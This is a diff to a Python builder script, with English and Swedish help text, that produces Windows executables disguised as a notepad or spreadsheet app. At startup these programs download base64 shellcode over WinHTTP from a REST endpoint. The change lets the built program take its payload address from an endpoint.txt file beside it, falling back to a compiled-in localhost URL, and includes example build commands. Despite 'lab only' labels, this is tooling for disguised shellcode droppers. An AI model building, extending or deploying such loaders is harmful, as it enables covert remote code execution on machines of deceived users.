@@ -356,7 +356,8 @@ TEXT = {
         "endpoint": "a REST endpoint (http:// or https://) that answers with JSON, "
                     "{\"payload\": \"<shellcode in base64>\"}. The built program fetches the "
                     "payload from it when it starts, with Windows' own WinHTTP, for an isolated "
-                    "lab only",
+                    "lab only. The program reads endpoint.txt next to itself first, and uses this "
+                    "address when that file is missing or holds no valid address",
         "icon": ".ico file as the program's icon",
         "reference": "build the reference version: the same window, without payload and shellcode",
         "lang": "language of the help menu and the messages (default: en)",
@@ -364,10 +365,10 @@ TEXT = {
                     "  python build_loader.py --skin notes --out dist/Anteckningar.exe   # the notepad\n"
                     "  python build_loader.py --skin sheet --reference --out dist/Kalkylark-reference.exe\n"
                     "  python build_loader.py --payload egen.bin --out dist/Egen.exe   # lab only: a payload of your own\n"
-                    "  python build_loader.py --endpoint http://localhost:8000/payload --out Egen.exe   # the program fetches the payload when it starts\n"
+                    "  python build_loader.py --endpoint http://localhost:8000/payload --out Egen.exe   # endpoint.txt next to the program is read first\n"
                     "  python build_loader.py                                          # the window",
         "ok": "[ OK  ]", "info": "[INFO ]", "fail": "[FAIL ]",
-        "endpoint_info": "The program fetches the payload from this endpoint when it starts:",
+        "endpoint_info": "Fallback endpoint, used by the program when endpoint.txt next to it is missing or invalid:",
         "building": "Building", "built": "Built", "file": "File", "size": "Size",
     },
     "sv": {
@@ -384,7 +385,9 @@ TEXT = {
                    "demolasten",
         "endpoint": "en REST-endpoint (http:// eller https://) som svarar med JSON, "
                     "{\"payload\": \"<shellcode i base64>\"}. Det byggda programmet hämtar lasten "
-                    "där när det startar, med Windows egna WinHTTP, endast för isolerad labb",
+                    "där när det startar, med Windows egna WinHTTP, endast för isolerad labb. "
+                    "Programmet läser endpoint.txt bredvid sig först och använder den här adressen "
+                    "när den filen saknas eller inte håller någon giltig adress",
         "icon": ".ico-fil som programmets ikon",
         "reference": "bygg en referensversion: samma fönster, men utan last och shellcode",
         "lang": "språk i hjälpmenyn och meddelandena (standard: en)",
@@ -392,10 +395,10 @@ TEXT = {
                     "  python build_loader.py --skin notes --out dist/Anteckningar.exe   # anteckningar\n"
                     "  python build_loader.py --skin sheet --reference --out dist/Kalkylark-reference.exe\n"
                     "  python build_loader.py --payload egen.bin --out dist/Egen.exe   # endast labb: en egen last\n"
-                    "  python build_loader.py --endpoint http://localhost:8000/payload --out Egen.exe   # programmet hämtar lasten när det startar\n"
+                    "  python build_loader.py --endpoint http://localhost:8000/payload --out Egen.exe   # endpoint.txt bredvid programmet läses först\n"
                     "  python build_loader.py                                          # fönstret",
         "ok": "[KLART]", "info": "[INFO ]", "fail": "[FEL  ]",
-        "endpoint_info": "Programmet hämtar lasten från den här endpointen när det startar:",
+        "endpoint_info": "Reservendpoint, som programmet använder när endpoint.txt bredvid det saknas eller är ogiltig:",
         "building": "Bygger", "built": "Byggde", "file": "Fil", "size": "Storlek",
     },
 }
@@ -538,6 +541,8 @@ def report_built(path: Path, language: str = "en") -> None:
 
 ENDPOINT_URL = "http://127.0.0.1:8000/payload"  # referensendpointens standardadress (endpoint_server.py)
 ENDPOINT_NAME = "Anteckningar-endpoint.exe"      # programmet i paketet som hämtar sin last där
+ENDPOINT_FILE = "endpoint.txt"                  # filen bredvid programmet med adressen, en rad
+ENDPOINT_TEXT = ENDPOINT_URL + "\n"             # paketets innehåll i den filen
 ENDPOINT_PATTERN = re.compile(r"^[\x21-\x7e]+$")  # ASCII och inga blanksteg
 
 
@@ -549,9 +554,10 @@ def demo_payload_bytes() -> bytes:
 def endpoint_url(url: str) -> str:
     """Kontrollerar endpointens adress och returnerar den oförändrad.
 
-    Adressen följer med i programmet, och WinHTTP läser den när programmet
-    startar. Den måste gå att skriva som en sträng i C: ASCII, inga blanksteg,
-    citattecken eller omvända snedstreck, och högst 2048 tecken.
+    Adressen följer med i programmet som reserv: WinHTTP läser den när programmet
+    startar utan en giltig endpoint.txt bredvid sig. Den måste gå att skriva som
+    en sträng i C: ASCII, inga blanksteg, citattecken eller omvända snedstreck,
+    och högst 2048 tecken.
     """
     try:
         parts = urlsplit(url)
